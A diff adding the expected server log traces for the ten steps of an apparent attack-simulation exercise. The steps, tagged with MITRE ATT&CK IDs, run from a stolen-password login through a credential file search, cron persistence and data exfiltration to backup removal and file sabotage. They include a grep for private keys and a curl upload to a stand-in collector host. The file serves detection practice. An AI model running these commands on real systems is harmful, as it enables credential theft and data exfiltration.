@@ -1,0 +1,51 @@
+# The traces of plan Copper Gull 1.0 (Chapter 36): for each step, the
+# line that a server is expected to write. Only the traces are here.
+# The plan itself stays with the exercise's control group.
+- id: E0
+  name: Log in with the supplier's password
+  technique: T1078
+  trace: "jump01 sshd-session: Accepted password for tidewell from
+    10.10.94.99 port 50000 ssh2"
+- id: E1
+  name: See who works here
+  technique: T1087.001
+  trace: "jump01 exec: tidewell: getent passwd"
+- id: E2
+  name: Find other servers
+  technique: T1018
+  trace: "jump01 exec: tidewell: getent hosts file01"
+- id: E3
+  name: Look for keys and passwords in files
+  technique: T1552.001
+  trace: "jump01 exec: tidewell: grep -rlsE PRIVATE KEY|password=
+    /opt /srv"
+- id: E4
+  name: Log in to the file server with the key
+  technique: T1021.004
+  trace: "file01 sshd-session: Accepted publickey for svc-copy from
+    10.10.94.5 port 50000 ssh2"
+- id: E5
+  name: Stay on the backup server with a cron job
+  technique: T1053.003
+  trace: "bkp01 crontab: (svc-copy) REPLACE (svc-copy)"
+- id: E6
+  name: Pack the dispatch folder
+  technique: T1560.001
+  trace: "file01 exec: svc-copy: tar -czf /tmp/cg.tgz -C /srv/share
+    dispatch"
+- id: E7
+  name: Send the package out
+  technique: T1048.003
+  trace: "file01 exec: svc-copy: curl -sf -T /tmp/cg.tgz
+    http://files.collector.example/cg.tgz"
+- id: E8
+  name: Take the backups away
+  technique: T1490
+  trace: "bkp01 files: renamed
+    /srv/backups/file01/dispatch-2027-06-01.tgz"
+  lines: 3
+- id: E9
+  name: Make the pick lists unusable
+  technique: T1486
+  trace: "file01 files: renamed /srv/share/dispatch/picklist-01.csv"
+  lines: 40
